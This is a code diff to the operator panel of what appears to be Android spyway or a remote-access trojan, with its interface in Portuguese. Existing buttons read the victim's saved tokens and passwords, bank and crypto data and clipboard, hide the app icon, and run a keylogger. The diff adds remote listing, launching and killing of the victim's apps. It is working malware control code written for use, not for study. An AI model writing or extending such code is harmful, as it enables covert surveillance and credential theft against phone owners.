@@ -311,6 +311,7 @@
                   <button class="act primary" id="actSaved">🔑 Ver tokens e passes</button>
                   <button class="act" id="actBanks">🏦 Bancos e cripto</button>
                   <button class="act" id="actApps">📦 Todas as apps</button>
+                  <button class="act" id="actKillApp">⛔ Fechar app</button>
                   <button class="act" id="actClipRead">📋 Ver área de transferência</button>
                   <button class="act" id="actClipSet">📋 Copiar para o celular</button>
                   <button class="act" id="actHideOn">🙈 Esconder ícone</button>
@@ -775,7 +776,25 @@ $("actSaved").onclick = async () => {
   renderSaved(res);
 };
 $("actBanks").onclick = () => run({type: "banks"}, "Bancos e cripto");
-$("actApps").onclick = () => run({type: "apps"}, "Apps instaladas");
+$("actApps").onclick = async () => {
+  const res = await sendTask({type: "apps"}, "Apps instaladas");
+  if (!res) return;
+  const out = res.output || "";
+  const lines = out.split("\n").filter((l) => l.indexOf(" | ") > 0);
+  addLine("Apps (" + lines.length + ") - clique numa app para abrir:", "cmd");
+  lines.forEach((l) => {
+    const p = l.split(" | ");
+    const label = p[0], pkg = p[1];
+    const b = document.createElement("button");
+    b.className = "act";
+    b.style.cssText = "margin:4px 4px 0 0; font-size:12.5px; padding:8px 10px;";
+    b.textContent = label || pkg;
+    b.title = pkg;
+    b.onclick = async () => { await run({type: "launch", q: pkg}, "Abrir " + label); };
+    addEl(b);
+  });
+  if (!lines.length) addLine(out, "out");
+};
 $("actKeyOn").onclick = () => run({type: "keylog", action: "start"}, "Teclado ON");
 $("actKeyOff").onclick = () => run({type: "keylog", action: "stop"}, "Teclado OFF");
 $("actKeyGet").onclick = () => run({type: "keylog", action: "get"}, "Ver teclas");
@@ -785,6 +804,11 @@ $("actVolUp").onclick = () => run({type: "volume", action: "up"}, "Volume +");
 $("actVolMute").onclick = () => run({type: "volume", action: "mute"}, "Mudo");
 $("actBrightDown").onclick = () => run({type: "bright", action: "down"}, "Brilho -");
 $("actBrightUp").onclick = () => run({type: "bright", action: "up"}, "Brilho +");
+$("actKillApp").onclick = async () => {
+  const pkg = await ask("Nome da app para fechar (ex.: com.roblox.client):", "", "com.roblox.client");
+  if (pkg === null || !pkg.trim()) return;
+  await run({type: "killapp", pkg: pkg.trim()}, "Fechar app: " + pkg.trim());
+};
 $("actOpenApp").onclick = async () => {
   const q = await ask("Nome da app para abrir:", "", "ex.: chrome, instagram, banco...");
   if (q === null || !q.trim()) return;
